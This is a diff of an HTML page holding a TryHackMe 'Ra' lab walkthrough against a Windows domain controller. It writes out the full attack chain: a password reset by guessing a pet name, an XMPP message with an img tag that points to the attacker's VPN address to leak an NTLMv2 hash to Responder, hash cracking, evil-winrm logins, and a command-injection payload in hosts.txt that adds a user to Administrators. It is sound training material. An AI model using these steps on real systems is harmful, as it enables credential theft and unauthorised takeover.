@@ -3,17 +3,13 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="description" content="Offensive security writeups, penetration testing labs, and CTF walkthroughs focused on web, network, and privilege escalation techniques.">
-    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe writeups, HackTheBox, CTF, cybersecurity, ethical hacking">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
     <meta name="author" content="Darkstar">
     <meta name="robots" content="index, follow">
-    <meta property="og:title" content="Pentest Writeups & Security Notes">
-    <meta property="og:description" content="Offensive security lab writeups and CTF walkthroughs.">
-    <meta property="og:type" content="website">
-    <meta property="og:url" content="https://th3d4rkst4r.github.io/">
-    <title>Ra 1.1 - TryHackMe - Walkthrough</title>
+    <title>TryHackMe - Ra 1.1 - Walkthrough — Darkstar</title>
     <link rel="icon" href="/favicon.svg" type="image/svg+xml">
-    
+
     <script src="../../../assets/js/theme.js"></script>
     <link rel="stylesheet" href="../../../assets/css/writeup.css">
     <link rel="stylesheet" href="../../../assets/css/global.css">
@@ -27,148 +23,163 @@
     <script src="../../../assets/js/writeup.js" defer></script>
 </head>
 <body>
-
+    <!-- Site header is injected by assets/js/nav.js -->
     <main>
         <article class="writeup">
             <div class="lab-header">
                 <h1 class="lab-title">TryHackMe - Ra 1.1 - Walkthrough</h1>
 
                 <ul class="lab-meta">
-                    <li><strong>Date:</strong> 25-03-2026</li>
-                    <li><strong>Platform:</strong> TryHackMe</li>
-                    <li><strong>Difficulty:</strong> Hard</li>
-                    <li><strong>Link:</strong> <a href="https://tryhackme.com/room/ra" target="_blank" rel="noopener noreferrer">Open Lab</a></li>
-                    <li><strong>Tags:</strong>
-                        <span class="tag">AD</span>
-                        <span class="tag">SMB</span>
-                        <span class="tag">XMPP</span>
-                    </li>
+                    <li><strong>Date</strong> 2026-03-25</li>
+                    <li><strong>Platform</strong> TryHackMe</li>
+                    <li><strong>Difficulty</strong> Hard</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://tryhackme.com/room/ra" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">AD</span> <span class="tag">SMB</span> <span class="tag">XMPP</span></li>
                 </ul>
             </div>
 
             <section class="writeup-section">
                 <h2 class="section-title">Reconnaissance</h2>
-                <p>I started by adding the target IP address to <b>/etc/hosts</b> as <b>windcorp.thm</b>.</p>
-                <p>Next, I began with an Nmap scan.</p>
-                <img src="images/nmap1.png" class="lab-image zoomable">
-                <p>A large number of ports were open, so I performed a version scan to identify the running services.</p>
-                <img src="images/nmap2.png" class="lab-image zoomable">
-                <div class="command-wrapper">
-                    <pre><code data-copy-content="sudo nmap -sV -p53,80,88,135,139,389,443,445,464,593,636,2179,3268-3269,3389,5222,5223,5229,5262,5263,5269-5270,5275-5276,5985,7070,7443,7777,9090-9091,9389,49668,49670-49673,49694,49928 -T4 windcorp.thm">└─$ sudo nmap -sV -p53,80,88,135,139,389,443,445,464,593,636,2179,3268-3269,3389,5222,5223,5229,5262,5263,5269-5270,5275-5276,5985,7070,7443,7777,9090-9091,9389,49668,49670-49673,49694,49928 -T4 windcorp.thm</code></pre>
-                </div>
-                <p>The main services identified were <b>Active Directory</b>, <b>Kerberos</b>, and <b>Openfire</b> (an XMPP server).</p>
-            </section>
 
+                <p>Lets start with an nmap scan of <b>windcorp.thm</b></p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- -sV -T4 windcorp.thm</div>
+    <pre><code data-copy-content="PORT      STATE SERVICE           VERSION&#10;53/tcp    open  domain            Simple DNS Plus&#10;80/tcp    open  http              Microsoft IIS httpd 10.0&#10;88/tcp    open  kerberos-sec      Microsoft Windows Kerberos (server time: 2026-03-25 22:30:07Z)&#10;135/tcp   open  msrpc             Microsoft Windows RPC&#10;139/tcp   open  netbios-ssn       Microsoft Windows netbios-ssn&#10;389/tcp   open  ldap              Microsoft Windows Active Directory LDAP (Domain: windcorp.thm, Site: Default-First-Site-Name)&#10;443/tcp   open  ssl/https?&#10;445/tcp   open  microsoft-ds?&#10;464/tcp   open  kpasswd5?&#10;593/tcp   open  ncacn_http        Microsoft Windows RPC over HTTP 1.0&#10;636/tcp   open  ldapssl?&#10;2179/tcp  open  vmrdp?&#10;3268/tcp  open  ldap              Microsoft Windows Active Directory LDAP (Domain: windcorp.thm, Site: Default-First-Site-Name)&#10;3269/tcp  open  globalcatLDAPssl?&#10;3389/tcp  open  ms-wbt-server     Microsoft Terminal Services&#10;5222/tcp  open  jabber            Ignite Realtime Openfire Jabber server 3.10.0 or later&#10;5223/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later&#10;5229/tcp  open  jaxflow?&#10;5262/tcp  open  jabber&#10;5263/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later&#10;5269/tcp  open  xmpp              Wildfire XMPP Client&#10;5270/tcp  open  ssl/xmpp          Wildfire XMPP Client&#10;5275/tcp  open  jabber            Ignite Realtime Openfire Jabber server 3.10.0 or later&#10;5276/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later&#10;5985/tcp  open  http              Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)&#10;7070/tcp  open  http              Jetty 9.4.18.v20190429&#10;7443/tcp  open  ssl/http          Jetty 9.4.18.v20190429&#10;7777/tcp  open  socks5            (No authentication; connection failed)&#10;9090/tcp  open  http              Jetty&#10;9091/tcp  open  ssl/http          Jetty&#10;9389/tcp  open  mc-nmf            .NET Message Framing&#10;49668/tcp open  msrpc             Microsoft Windows RPC&#10;49670/tcp open  ncacn_http        Microsoft Windows RPC over HTTP 1.0&#10;49672/tcp open  msrpc             Microsoft Windows RPC&#10;49673/tcp open  msrpc             Microsoft Windows RPC&#10;49694/tcp open  msrpc             Microsoft Windows RPC&#10;49928/tcp open  msrpc             Microsoft Windows RPC&#10;&#10;Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .">PORT      STATE SERVICE           VERSION
+53/tcp    open  domain            Simple DNS Plus
+80/tcp    open  http              Microsoft IIS httpd 10.0
+88/tcp    open  kerberos-sec      Microsoft Windows Kerberos (server time: 2026-03-25 22:30:07Z)
+135/tcp   open  msrpc             Microsoft Windows RPC
+139/tcp   open  netbios-ssn       Microsoft Windows netbios-ssn
+389/tcp   open  ldap              Microsoft Windows Active Directory LDAP (Domain: windcorp.thm, Site: Default-First-Site-Name)
+443/tcp   open  ssl/https?
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http        Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ldapssl?
+2179/tcp  open  vmrdp?
+3268/tcp  open  ldap              Microsoft Windows Active Directory LDAP (Domain: windcorp.thm, Site: Default-First-Site-Name)
+3269/tcp  open  globalcatLDAPssl?
+3389/tcp  open  ms-wbt-server     Microsoft Terminal Services
+5222/tcp  open  jabber            Ignite Realtime Openfire Jabber server 3.10.0 or later
+5223/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later
+5229/tcp  open  jaxflow?
+5262/tcp  open  jabber
+5263/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later
+5269/tcp  open  xmpp              Wildfire XMPP Client
+5270/tcp  open  ssl/xmpp          Wildfire XMPP Client
+5275/tcp  open  jabber            Ignite Realtime Openfire Jabber server 3.10.0 or later
+5276/tcp  open  ssl/jabber        Ignite Realtime Openfire Jabber server 3.10.0 or later
+5985/tcp  open  http              Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+7070/tcp  open  http              Jetty 9.4.18.v20190429
+7443/tcp  open  ssl/http          Jetty 9.4.18.v20190429
+7777/tcp  open  socks5            (No authentication; connection failed)
+9090/tcp  open  http              Jetty
+9091/tcp  open  ssl/http          Jetty
+9389/tcp  open  mc-nmf            .NET Message Framing
+49668/tcp open  msrpc             Microsoft Windows RPC
+49670/tcp open  ncacn_http        Microsoft Windows RPC over HTTP 1.0
+49672/tcp open  msrpc             Microsoft Windows RPC
+49673/tcp open  msrpc             Microsoft Windows RPC
+49694/tcp open  msrpc             Microsoft Windows RPC
+49928/tcp open  msrpc             Microsoft Windows RPC
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</code></pre>
+</div>
+                <p>We can see that this is a Domain Controller running an http & OpenFire server (XMPP).</p>
+            </section>
             <section class="writeup-section">
                 <h2 class="section-title">Enumeration</h2>
+
                 <p>Browsing to port <b>80</b>, I found a <b>Reset Password</b> feature.</p>
-                <img src="images/resetPassword.png" class="lab-image zoomable">
+                <img src="images/resetPassword.png" class="lab-image zoomable" alt="">
                 <p>This required a username and a personal question.</p>
-
                 <p>Inspecting the page source revealed the following line:</p>
-                <span class="path">&lt;img src="img/lilyleAndSparky.jpg"&gt;</span>
+                <p><span class="path">&lt;img src="img/lilyleAndSparky.jpg"&gt;</span></p>
                 <p>This suggested a username and pet name: <b>Sparky</b>. I used these details to reset the password.</p>
-                <img src="images/enteredPetName.png" class="lab-image zoomable">
+                <img src="images/enteredPetName.png" class="lab-image zoomable" alt="">
                 <p>The password was successfully reset:</p>
-                <img src="images/newPassword.png" class="lab-image zoomable">
-
+                <img src="images/newPassword.png" class="lab-image zoomable" alt="">
                 <p>Using the new credentials, I enumerated the SMB server:</p>
-                <img src="images/listShares.png" class="lab-image zoomable">
-
+                <img src="images/listShares.png" class="lab-image zoomable" alt="">
                 <p>This confirmed that the credentials were valid. I accessed the <b>Shared</b> share:</p>
-
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="smbclient //windcorp.thm/Shared -U lilyle">└─$ smbclient //windcorp.thm/Shared -U lilyle</code></pre>
-                </div>
-                <img src="images/firstFlagListed.png" class="lab-image zoomable">
+    <pre><code data-copy-content="smbclient //windcorp.thm/Shared -U lilyle">└─$ smbclient //windcorp.thm/Shared -U lilyle</code></pre>
+</div>
+                <img src="images/firstFlagListed.png" class="lab-image zoomable" alt="">
                 <p>This allowed me to retrieve the first flag:</p>
-                <img src="images/firstFlag.png" class="lab-image zoomable">
-
+                <img src="images/firstFlag.png" class="lab-image zoomable" alt="">
                 <p>Inside the share, I found multiple binaries for <b>Spark 2.8.3</b>, an XMPP client vulnerable to CVE-2020-12772.<br>
-                This vulnerability was discovered by the room authors. This likely indicates that the organization is using this version internally.</p>
-
+This vulnerability was discovered by the room authors. This likely indicates that the organization is using this version internally.</p>
                 <p>I logged in using the xmpp account of <b>lilyle</b> with the new password.<br>
-                    I then followed <a href="https://github.com/theart42/cves/blob/master/cve-2020-12772/CVE-2020-12772.md" class="link">this article</a> and started a <b>Responder</b> server on my VPN interface:</p>
+I then followed <a href="https://github.com/theart42/cves/blob/master/cve-2020-12772/CVE-2020-12772.md" class="link">this article</a> and started a <b>Responder</b> server on my VPN interface:</p>
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="sudo responder -I tun0">└─$ sudo responder -I tun0</code></pre>
-                </div>
+    <pre><code data-copy-content="sudo responder -I tun0">└─$ sudo responder -I tun0</code></pre>
+</div>
             </section>
-
             <section class="writeup-section">
                 <h2 class="section-title">Exploitation</h2>
+
                 <p>On port <b>80</b>, there was a list showing currently active XMPP users:</p>
-                <img src="images/onlineBuse.png" class="lab-image zoomable">
-
-                <p>Since <b>buse</b> was online, I sent the following message to <b>buse@fire.windcorp.thm</b>: 
-                    <span class="path"><b>&lt;img src="http://VPN_IP_HERE/image.jpg"&gt;</b> </span>
-                </p>
-                <br>    
+                <img src="images/onlineBuse.png" class="lab-image zoomable" alt="">
+                <p>Since <b>buse</b> was online, I sent the following message to <b>buse@fire.windcorp.thm</b>:
+<span class="path"><b>&lt;img src="http://VPN_IP_HERE/image.jpg"&gt;</b> </span></p>
                 <p>And within seconds, I captured an NTLMv2 hash with responder:</p>
-                <img src="images/NTLMhash.png" class="lab-image zoomable">
-
+                <img src="images/NTLMhash.png" class="lab-image zoomable" alt="">
                 <p>I cracked the hash using Hashcat on my host machine:</p>
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="hashcat -m 5600 -a 0 hash.txt rockyou.txt">└─$ hashcat -m 5600 -a 0 hash.txt rockyou.txt</code></pre>
-                </div>
+    <pre><code data-copy-content="hashcat -m 5600 -a 0 hash.txt rockyou.txt">└─$ hashcat -m 5600 -a 0 hash.txt rockyou.txt</code></pre>
+</div>
                 <p>And extracted the cracked password using:</p>
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="hashcat -m 5600 hash.txt --show">└─$ hashcat -m 5600 hash.txt --show</code></pre>
-                </div>
-
-                <img src="images/crackedHash.png" class="lab-image zoomable">
-
+    <pre><code data-copy-content="hashcat -m 5600 hash.txt --show">└─$ hashcat -m 5600 hash.txt --show</code></pre>
+</div>
+                <img src="images/crackedHash.png" class="lab-image zoomable" alt="">
                 <p>Using <b>evil-winrm</b>, I obtained a shell as <b>buse</b> with the cracked credentials and retrieved the second flag:</p>
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="evil-winrm -i windcorp.thm -u buse -p PASSWORD_HERE">└─$ evil-winrm -i windcorp.thm -u buse -p PASSWORD_HERE</code></pre>
-                </div>
-                <img src="images/secondFlag.png" class="lab-image zoomable">
-
+    <pre><code data-copy-content="evil-winrm -i windcorp.thm -u buse -p PASSWORD_HERE">└─$ evil-winrm -i windcorp.thm -u buse -p PASSWORD_HERE</code></pre>
+</div>
+                <img src="images/secondFlag.png" class="lab-image zoomable" alt="">
                 <p>While enumerating the system, I found the <b>C:\scripts</b> directory containing a PowerShell script named <b>checkservers.ps1</b>.<br>
-                <b>checkservers.ps1</b> is being executed by an administative process<br>
-                The script reads from <b>C:\Users\brittanycr\hosts.txt</b> and executes everything that's in there.<br>
-                Although I could not access this file as the current user (buse), I was able to reset <b>brittanycr</b>'s password and add her to the <b>Remote Management Users</b> group:</p>
-
-                <div class="command-wrapper">
-                    <pre><code data-copy-content="net user brittanycr Pass123! /domain">net user brittanycr Pass123! /domain</code></pre>
-                </div>
-
-                <div class="command-wrapper">
-                    <pre><code data-copy-content="net localgroup &quot;Remote Management Users&quot; brittanycr /add">net localgroup "Remote Management Users" brittanycr /add</code></pre>
-                </div>
-
+<b>checkservers.ps1</b> is being executed by an administative process<br>
+The script reads from <b>C:\Users\brittanycr\hosts.txt</b> and executes everything that's in there.<br>
+Although I could not access this file as the current user (buse), I was able to reset <b>brittanycr</b>'s password and add her to the <b>Remote Management Users</b> group:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="net user brittanycr Pass123! /domain">net user brittanycr Pass123! /domain</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="net localgroup &quot;Remote Management Users&quot; brittanycr /add">net localgroup &quot;Remote Management Users&quot; brittanycr /add</code></pre>
+</div>
                 <p>I then logged in as <b>brittanycr</b>:</p>
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="evil-winrm -i windcorp.thm -u brittanycr -p 'Pass123!'">└─$ evil-winrm -i windcorp.thm -u brittanycr -p 'Pass123!'</code></pre>
-                </div>              
-
+    <pre><code data-copy-content="evil-winrm -i windcorp.thm -u brittanycr -p 'Pass123!'">└─$ evil-winrm -i windcorp.thm -u brittanycr -p 'Pass123!'</code></pre>
+</div>
                 <p>From this shell, I was able to read and modify <b>hosts.txt</b>:</p>
-
-                <div class="command-wrapper"><pre><code data-copy-content="cd C:\Users\brittanycr">cd C:\Users\brittanycr</code></pre></div>
-                <div class="command-wrapper"><pre><code data-copy-content="type hosts.txt">type hosts.txt</code></pre></div>
-
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="cd C:\Users\brittanycr">cd C:\Users\brittanycr</code></pre>
+</div>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="type hosts.txt">type hosts.txt</code></pre>
+</div>
                 <p>I inserted the following payload to exploit command injection in the scheduled script and add <b>brittanycr</b> to the Administrators group:</p>
-
-                <div class="command-wrapper">
-                    <pre><code data-copy-content="Set-Content C:\Users\brittanycr\hosts.txt '127.0.0.1; net localgroup administrators brittanycr /add'">Set-Content C:\Users\brittanycr\hosts.txt '127.0.0.1; net localgroup administrators brittanycr /add'</code></pre>
-                </div>
-
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="Set-Content C:\Users\brittanycr\hosts.txt '127.0.0.1; net localgroup administrators brittanycr /add'">Set-Content C:\Users\brittanycr\hosts.txt '127.0.0.1; net localgroup administrators brittanycr /add'</code></pre>
+</div>
                 <p>After about 45 seconds (the script execution interval), the privileges were escalated. I then connected via RDP:</p>
-
                 <div class="command-wrapper">
-                    <pre><code data-copy-content="xfreerdp /u:brittanycr /p:Pass123! /v:windcorp.thm /cert:ignore">└─$ xfreerdp /u:brittanycr /p:Pass123! /v:windcorp.thm /cert:ignore</code></pre>
-                </div>
+    <pre><code data-copy-content="xfreerdp /u:brittanycr /p:Pass123! /v:windcorp.thm /cert:ignore">└─$ xfreerdp /u:brittanycr /p:Pass123! /v:windcorp.thm /cert:ignore</code></pre>
+</div>
             </section>
-
             <section class="writeup-section">
                 <h2 class="section-title">Post-Exploitation</h2>
-                <p>Finally, I navigated to <b>C:\Users\Administrator\Desktop</b> and retrieved <b>Flag3.txt</b>:</p>
-                <img src="images/lastFlag.png" class="lab-image zoomable">
 
-                <br><br>
+                <p>Finally, I navigated to <b>C:\Users\Administrator\Desktop</b> and retrieved <b>Flag3.txt</b>:</p>
+                <img src="images/lastFlag.png" class="lab-image zoomable" alt="">
                 <p>That's it, we got the last flag. Thanks for reading! I hope you learned something new.</p>
+            </section>
         </article>
     </main>
-    
+
     <footer>
         Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
     </footer>
